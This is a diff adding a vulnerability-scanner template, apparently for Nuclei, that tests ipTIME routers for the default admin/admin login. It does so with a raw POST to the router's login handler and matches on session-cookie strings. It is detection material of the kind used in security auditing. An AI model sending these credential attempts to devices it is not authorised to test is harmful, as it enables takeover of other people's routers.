@@ -1,0 +1,45 @@
+id: iptime-default-login
+name: ipTIME Default Login
+author: gy741
+severity: high
+description: ipTIME default admin credentials were discovered.
+tags:
+- iptime
+- default-login
+- vuln
+- nuclei
+references:
+- https://www.freewebtools.com/IPTIME/
+info:
+  cwe-id: CWE-522
+  cvss-score: 8.3
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /sess-bin/login_handler.cgi HTTP/1.1
+
+    Host: {{Host}}
+
+    Referer: {{BaseURL}}/sess-bin/login_session.cgi
+
+
+    username={{username}}&passwd={{password}}'
+  attack: pitchfork
+  payloads:
+    username:
+    - admin
+    password:
+    - admin
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    condition: and
+    words:
+    - setCookie
+    - efm_session_id
+    - login.cgi
